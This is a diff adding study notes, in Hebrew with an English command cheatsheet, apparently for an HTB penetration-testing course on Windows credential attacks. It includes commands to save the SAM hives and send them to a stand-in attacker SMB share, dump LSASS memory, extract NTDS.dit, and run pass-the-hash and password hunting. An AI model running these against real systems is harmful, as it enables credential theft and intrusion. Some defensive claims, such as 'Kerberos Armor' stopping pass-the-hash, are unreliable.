@@ -198,6 +198,196 @@
 **כתב גילוי נאות:** מידע זה נועד למטרות חינוכיות בלבד. שימוש לרעה בכלים או בטכניקות אלו עלול להיות בלתי חוקי ולגרום נזק. 
 
 
+# Windows Local Password Attacks
+
+בהחלט, הנה סיכום של התוכן בדף זה ב-5 נקודות, תוך פישוט למונחים ברורים יותר:
+
+1. **גישה ל-SAM ו-LSASS:** 
+   * SAM (Security Accounts Manager) הוא מסד הנתונים המכיל את הסיסמאות של משתמשים מקומיים במערכת Windows.
+   * LSASS (Local Security Authority Subsystem Service) הוא שירות המנהל אימות וזכרון מטמון של פרטי התחברות.
+   * ניתן להעתיק את קבצי ה-registry הקשורים ל-SAM ולגבות את זיכרון התהליך של LSASS לצורך ניתוח לא מקוון (offline).
+
+2. **כלים לניתוח לא מקוון:** 
+   * `secretsdump.py`: כלי לחילוץ סיסמאות (hashes) מקבצי SAM.
+   * `pypykatz`: כלי דומה ל-Mimikatz, אך פועל על לינוקס, ומאפשר חילוץ מגוון רחב של נתוני אימות (כולל סיסמאות טקסט רגיל במקרים מסוימים) מזיכרון LSASS.
+   * `hashcat`: כלי לפיצוח סיסמאות מוצפנות.
+
+3. **התקפה על Active Directory:**
+   * Active Directory הוא שירות ספריות לניהול מרכזי של משתמשים ומחשבים ברשתות Windows.
+   * ניתן לבצע התקפות מילון כדי לנחש סיסמאות של משתמשים בדומיין.
+   * ניתן להעתיק את קובץ NTDS.dit המכיל את מסד הנתונים של Active Directory ולנסות לחלץ ממנו סיסמאות.
+   * `crackmapexec` יכול לסייע גם בהתקפות אלו וגם בחילוץ קובץ NTDS.dit.
+
+4. **Pass-the-Hash:**
+   * טכניקה המאפשרת שימוש ב-hash של סיסמה (במקום בסיסמה עצמה) כדי לקבל הרשאות של משתמש.
+   * שימושית במיוחד במערכות Windows לאחר פריצה ראשונית.
+   * `evil-winrm` מאפשר שימוש ב-Pass-the-Hash לצורך התחברות מרחוק.
+
+5. **Credential Hunting:**
+   * חיפוש אחר סיסמאות ונתוני אימות אחרים במערכת שנפרצה.
+   * כלים כמו `findstr` ו- `LaZagne` יכולים לסייע בחיפוש זה.
+   * חשוב להתמקד במיקומים רלוונטיים בהתאם לסוג המערכת והמשתמש. 
+
+**נקודות חשובות הדורשות הקשר נוסף:**
+
+* **הגנות מפני התקפות אלו:** כיצד ארגונים יכולים להגן על עצמם מפני התקפות אלו (למשל, הגדרות GPO, ניטור, EDR).
+* **Pass-the-Hash:** הסבר מעמיק יותר על הטכניקה וכיצד למנוע אותה.
+* **Kerberos ו-Active Directory:** הסבר על אופן פעולתם והקשרם לאבטחת מידע.
+* **Mimikatz:** כיצד הכלי פועל והאם קיימים אמצעים לזיהוי ונטרול שלו. 
+
+
+
+
+## ניתוח מעמיק של HTB CPTS: הסברים והקשרים - התקפות על SAM ו-Active Directory
+
+### 1. SAM (Security Accounts Manager) ו- LSASS (Local Security Authority Subsystem Service)
+
+* **SAM:**
+    * **מה זה?** מסד נתונים מקומי במערכות Windows המאחסן מידע על משתמשים מקומיים, כולל **hash** של הסיסמאות שלהם.
+    * **חשיבות:** גישה ל-SAM מאפשרת לתוקף לנסות לפצח את ה-hashes של הסיסמאות, ובכך לקבל גישה לחשבונות משתמשים.
+    * **הקשר נוסף:** 
+        * **LM hash ו-NTLM hash:** שתי שיטות שונות לאחסון hash של סיסמאות ב-SAM. LM hash נחשב לפחות מאובטח ואינו בשימוש במערכות Windows מודרניות.
+        * **Syskey:** מנגנון הצפנה נוסף המגן על SAM. 
+
+* **LSASS:**
+    * **מה זה?** שירות קריטי במערכות Windows המנהל אימות, הרשאות וגישה לזיכרון מטמון של פרטי התחברות.
+    * **חשיבות:** גישה לזיכרון של LSASS יכולה לחשוף סיסמאות בטקסט רגיל, hashes של סיסמאות, מפתחות הצפנה ועוד.
+    * **הקשר נוסף:** 
+        * **Pass-the-Hash:** טכניקת תקיפה המנצלת את העובדה ש-LSASS מאחסן hashes של סיסמאות בזיכרון כדי לקבל גישה למשאבים ברשת ללא צורך בסיסמה עצמה.
+        * **Kerberos:** פרוטוקול אימות ברשת המשמש בסביבות Windows Domain. LSASS מאחסן מידע הקשור ל-Kerberos, כמו כרטיסים (tickets), שניתן לנצל אותם לתנועה רוחבית ברשת.
+        * **DPAPI (Data Protection API):** ממשק המשמש להצפנת נתונים רגישים במערכת. LSASS מאחסן את מפתח ה-masterkey של DPAPI, שניתן להשתמש בו כדי לפענח נתונים מוצפנים, כמו סיסמאות שמורות בדפדפנים.
+
+### 2. כלים לניתוח לא מקוון
+
+* **`secretsdump.py`**: 
+    * חלק מחבילת Impacket.
+    * מאפשר חילוץ hashes של סיסמאות מקבצי SAM ו-SYSTEM.
+    * דורש גישה לקבצים אלו, שלרוב מצריכים הרשאות מנהל מערכת.
+
+* **`pypykatz`**: 
+    * מימוש של Mimikatz בשפת Python, המאפשר הרצה גם על מערכות Linux.
+    * יכול לחלץ מגוון רחב של נתוני אימות מזיכרון LSASS, כולל:
+        * סיסמאות בטקסט רגיל (במקרים מסוימים, כמו ב-WDIGEST).
+        * Hashes של סיסמאות (NTLM, LM).
+        * מפתחות הצפנה (למשל, DPAPI masterkeys).
+        * כרטיסי Kerberos.
+    * דורש גישה לקובץ dump של זיכרון LSASS.
+
+* **`hashcat`**: 
+    * כלי מהיר ויעיל לפיצוח מגוון רחב של hashes של סיסמאות.
+    * תומך במגוון רחב של אלגוריתמי hash ומצבי תקיפה.
+    * יכול להשתמש ברשימות סיסמאות, כללי מוטציה והתקפות כוח גס.
+
+### 3. התקפה על Active Directory
+
+* **Active Directory (AD):** שירות ספריות לניהול מרכזי של משתמשים, מחשבים ומשאבים ברשתות Windows. מכיל מידע רגיש רב, כולל סיסמאות של משתמשים בדומיין.
+* **NTDS.dit:** קובץ מסד הנתונים של Active Directory. מכיל את כל המידע על המשתמשים, הקבוצות והמחשבים בדומיין, כולל hashes של סיסמאות.
+* **התקפות אפשריות:**
+    * **התקפות מילון:** ניסיונות התחברות מרובים לחשבונות בדומיין באמצעות שמות משתמש וסיסמאות נפוצות או מותאמות אישית.
+    * **גניבת NTDS.dit:** העתקת קובץ NTDS.dit וחילוץ hashes של סיסמאות ממנו.
+* **הגנות:**
+    * **סיסמאות חזקות ומורכבות למשתמשים.**
+    * **הגבלת הרשאות גישה ל-Domain Controllers.**
+    * **ניטור וזיהוי של פעילות חשודה.**
+
+### 4. Pass-the-Hash ו-Credential Hunting
+
+* **Pass-the-Hash (PtH):**
+    * **מה זה?** טכניקת תקיפה המאפשרת שימוש ב-hash של סיסמה (במקום בסיסמה עצמה) כדי לקבל הרשאות של משתמש.
+    * **יתרונות לתוקף:** לא צריך לפצח את הסיסמה עצמה, קשה יותר לזיהוי.
+    * **הגנות:**
+        * **Kerberos Armor:** הגנה מובנית ב-Windows המקשה על ביצוע PtH.
+        * **הגבלת הרשאות ניהול.**
+        * **ניטור וזיהוי של פעילות חשודה.**
+
+* **Credential Hunting:**
+    * **מה זה?** חיפוש אחר סיסמאות ונתוני אימות אחרים במערכת שנפרצה.
+    * **כלים:** `findstr`, `LaZagne` ועוד.
+    * **מיקומים נפוצים:** קבצי הגדרות, קבצי script, מסמכים, היסטוריית דפדפן, מנהלי סיסמאות ועוד.
+    * **חשיבות:** יכול לספק לתוקף גישה לחשבונות ומשאבים נוספים ברשת.
+
+### 5. סיכום והקשר נוסף
+
+התקפות על SAM, LSASS ו-Active Directory הן טכניקות נפוצות ויעילות שבהן תוקפים משתמשים כדי לקבל גישה למערכות Windows ולנתונים רגישים. הבנת הטכניקות הללו והכלים המשמשים לביצוען חיונית לכל מי שעוסק באבטחת מידע.
+
+**הקשר נוסף:**
+
+* **הגנות מתקדמות:** בנוסף להמלצות שהוזכרו, ארגונים יכולים להשתמש בטכנולוגיות מתקדמות יותר כמו **LAPS (Local Administrator Password Solution)** לניהול סיסמאות מקומיות, ו- **Privileged Access Management (PAM)** לניהול גישה מורשה.
+* **EDR (Endpoint Detection and Response):** פתרונות EDR יכולים לזהות ולמנוע פעולות חשודות הקשורות להתקפות על SAM, LSASS ו-Active Directory.
+* **מודעות אבטחת מידע:** הדרכת משתמשים בנושא סיסמאות חזקות וסיכוני אבטחה אחרים היא קריטית למניעת התקפות.
+
 
 
 ![image](https://github.com/user-attachments/assets/7af972e6-8210-4477-bb66-50248592d357)
+
+
+## HTB CPTS: Attacking & Cracking Passwords on Windows Cheatsheet
+
+**Attacking the SAM Database**
+
+1. **Copy Registry Hives (Local Admin Access Required)**
+   * `reg.exe save hklm\sam C:\sam.save` 
+   * `reg.exe save hklm\system C:\system.save`
+   * `reg.exe save hklm\security C:\security.save` (Optional, useful for domain-joined hosts)
+
+2. **Transfer Hives to Attacker Machine**
+   * **On Attacker:** `sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py -smb2support CompData /home/your_user/share_directory`
+   * **On Target:** `move sam.save \\attacker_ip\CompData` (Repeat for other hives)
+
+3. **Dump Hashes Offline**
+   * `python3 /usr/share/doc/python3-impacket/examples/secretsdump.py -sam sam.save -system system.save LOCAL`
+
+4. **Crack Hashes (using Hashcat)**
+   * `hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt` 
+   * `-m 1000`: Specifies NTLM hash type
+
+**Attacking LSASS Process Memory**
+
+1. **Find LSASS PID**
+   * **CMD:** `tasklist /svc`
+   * **PowerShell:** `Get-Process lsass`
+
+2. **Create Memory Dump**
+   * **PowerShell (Elevated):** `rundll32 C:\windows\system32\comsvcs.dll, MiniDump <LSASS_PID> C:\lsass.dmp full`
+   * **Transfer `lsass.dmp` to attacker machine**
+
+3. **Extract Credentials (using pypykatz)**
+   * `pypykatz lsa minidump /path/to/lsass.dmp`
+
+4. **Crack Hashes (if needed)**
+   * Same as step 4 in "Attacking SAM Database"
+
+**Attacking Active Directory**
+
+1. **Dictionary Attacks (using CrackMapExec)**
+   * `crackmapexec smb <DC_IP> -u <username> -p <password_list>`
+
+2. **Capture NTDS.dit (using CrackMapExec)**
+   * `crackmapexec smb <DC_IP> -u <username> -p <password> --ntds`
+
+3. **Crack Hashes or Pass-the-Hash**
+   * **Crack:** Same as step 4 in "Attacking SAM Database"
+   * **Pass-the-Hash (with Evil-WinRM):**
+     * `evil-winrm -i <target> -u <username> -H <hash>`
+
+**Credential Hunting**
+
+1. **Windows Search**
+   * Use keywords like "password", "creds", "config" in Windows search bar
+
+2. **Lazagne**
+   * `start lazagne.exe all` (Run all modules)
+   * `start lazagne.exe all -vv` (Verbose output)
+
+3. **Findstr**
+   * `findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.git *.ps1 *.yml`
+
+**Additional Considerations**
+
+* **Password Policies:** Consider password complexity requirements when creating wordlists.
+* **Defense:** Use strong & unique passwords, MFA, patch systems, monitor logs.
+* **Further Research:** Kerberos, Active Directory attacks, Mimikatz, Pass-the-Hash, Zero Trust model.
+
+**Disclaimer:** This information is for educational purposes only. Misuse of these tools or techniques can be illegal and cause harm. 
+
+
